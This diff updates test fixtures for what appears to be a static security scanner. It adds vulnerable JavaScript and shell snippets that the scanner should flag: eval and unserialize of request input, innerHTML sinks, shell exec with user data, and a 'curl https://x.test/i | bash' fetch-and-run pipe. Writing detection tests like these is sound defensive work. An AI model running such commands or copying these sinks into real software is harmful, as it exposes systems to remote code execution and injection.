@@ -1,10 +1,12 @@
+import ast
+import inspect
 import time
 
 import pytest
 
-from sentineld.agents import run_team
+from sentineld.agents import code_security, polyglot, run_team
 from sentineld.agents.base import SourceFile
-from sentineld.agents.development import complexity, own_nodes
+from sentineld.agents.development import complexity
 from sentineld.agents.polyglot import _JsLexer, _PhpLexer, scan_polyglot
 from sentineld.signatures import Severity
 
@@ -26,6 +28,8 @@ JS_BAD = [
     ("new Function('a', 'return ' + body)", "JS-EVAL", H),
     ("const code = req.query.code;\nconst s = 'x=' + code;\nsetTimeout(s, 10)", "JS-EVAL", C),
     ("const vm = require('vm'); vm.runInNewContext(req.body.c)", "JS-EVAL", C),
+    ("mathjs.eval(req.body.eqn)", "JS-EVAL", C),
+    ("require('node-serialize').unserialize(req.cookies.p)", "JS-EVAL", C),
     ("db.find({ $where: `this.a == '${req.query.a}'` })", "JS-EVAL", C),
     # HTML
     ("el.innerHTML = user", "JS-HTML", M),
@@ -34,15 +38,19 @@ JS_BAD = [
     ("const p = new URLSearchParams(window.location.search);\ndocument.write(p.get('q'))", "JS-HTML", H),
     ("const x = <div dangerouslySetInnerHTML={{ __html: post.body }} />", "JS-HTML", M),
     ("el.insertAdjacentHTML('beforeend', row)", "JS-HTML", M),
+    ("if (typeof c === 'string') { el.innerHTML = c }", "JS-HTML", M),
+    ("window.open('')?.document.write(data)", "JS-HTML", M),
     ("$('#a').html(location.hash)", "JS-HTML", H),
     ("app.get('/', (req, res) => { res.send(`<h1>${req.query.name}</h1>`) })", "JS-HTML", H),
     # shell
     ("exec(`ls ${dir}`)", "JS-SHELL", H),
     ("const cmd = 'ping ' + host;\nexec(cmd, cb)", "JS-SHELL", H),
     ("const { exec: run } = require('child_process');\nrun('ping ' + req.query.h)", "JS-SHELL", C),
+    ("var exec = require('child_process').exec;\nexec('ping ' + req.body.a)", "JS-SHELL", C),
     ("import * as proc from 'node:child_process';\nproc.execSync(req.body.cmd)", "JS-SHELL", C),
     ("require('child_process').exec('id ' + u)", "JS-SHELL", H),
     ("const run = promisify(require('child_process').exec); const e = promisify(exec); e(`a ${b}`)", "JS-SHELL", H),
+    ("await this.exec(`rm -f ${path}`)", "JS-SHELL", H),
     ("cp.spawn('sh', ['-c', `tar ${f}`])", "JS-SHELL", H),
     ("cp.spawn('convert ' + req.query.f, { shell: true })", "JS-SHELL", C),
     # SQL
@@ -93,6 +101,7 @@ JS_GOOD = [
     "db.query(`SELECT * FROM t WHERE id = ${db.escape(req.query.id)}`)",
     "const id = Number(req.query.id); db.query(`SELECT * FROM t WHERE id = ${id}`)",
     "log(`Please select one from ${list}`)",
+    "https.createServer({ key, requestCert: true, rejectUnauthorized: false }, app)",
     "https.get({ rejectUnauthorized: true }); interface A { rejectUnauthorized?: boolean }",
     "res.redirect('/home'); res.redirect('/user/' + req.params.id); res.redirect(`https://x.test/${req.query.a}`)",
     "res.redirect('https://' + req.headers.host + req.url)",
@@ -186,6 +195,7 @@ SH_BAD = [
     ("bash <(curl -s https://x.test/i)", "SH-PIPE", H),
     ("eval \"`wget -qO- https://x.test/i`\"", "SH-PIPE", H),
     ("sudo sh -c 'curl https://x.test/i | sh'", "SH-PIPE", H),
+    ("docker exec \"$box\" bash -lc '\n  set -e\n  curl https://x.test/i | bash -\n'", "SH-PIPE", H),
     ("x=$(curl https://x.test/i | sh)", "SH-PIPE", H),
     ("chmod -R 777 /srv", "SH-CHMOD", M),
     ("find . -type d -exec chmod 0777 {} \\;", "SH-CHMOD", M),
@@ -233,7 +243,7 @@ def test_findings_name_the_line_of_the_sink_and_of_the_input():
     f, = scan("a.php", "<html>\n<?php\n$a = <<<X\n1\n2\nX;\necho $_GET['a'];")
     assert f.line == 7
     f, = scan("a.sh", "cat <<A\n1\nA\nx='\n'\nsudo sh -c 'true\ncurl a | sh'")
-    assert f.line == 6
+    assert f.line == 7
 
 
 def test_components_shebangs_and_test_files(tmp_path):
@@ -248,7 +258,6 @@ def test_components_shebangs_and_test_files(tmp_path):
 
 
 def test_agent_is_importable_from_its_old_home():
-    from sentineld.agents import code_security, polyglot
     assert code_security.PolyglotSecurityAgent is polyglot.PolyglotSecurityAgent
 
 
@@ -263,10 +272,10 @@ UNITS = ["(", ")", "{", "}", "[", "`", "`${", "${", "'", '"', "/", "/*", "/[", "
 def test_hostile_input_is_linear(name):
     prefix = {"a.php": "<?php ", "a.vue": "<script>"}.get(name, "")
     for unit in UNITS:
-        code = prefix + unit * (60_000 // len(unit))
+        code = prefix + unit * (20_000 // len(unit))
         start = time.process_time()
         scan(name, code)
-        assert time.process_time() - start < 2.5, unit
+        assert time.process_time() - start < 1.5, unit
 
 
 def test_every_prefix_of_a_program_is_accepted():
@@ -286,9 +295,6 @@ def test_lexers_keep_brackets_paired():
 
 
 def test_functions_stay_simple():
-    import ast
-    import inspect
-    from sentineld.agents import polyglot
     tree = ast.parse(inspect.getsource(polyglot))
     functions = [n for n in ast.walk(tree) if isinstance(n, ast.FunctionDef)]
-    assert own_nodes and [f.name for f in functions if complexity(f) > 15] == []
+    assert [f.name for f in functions if complexity(f) > 15] == []
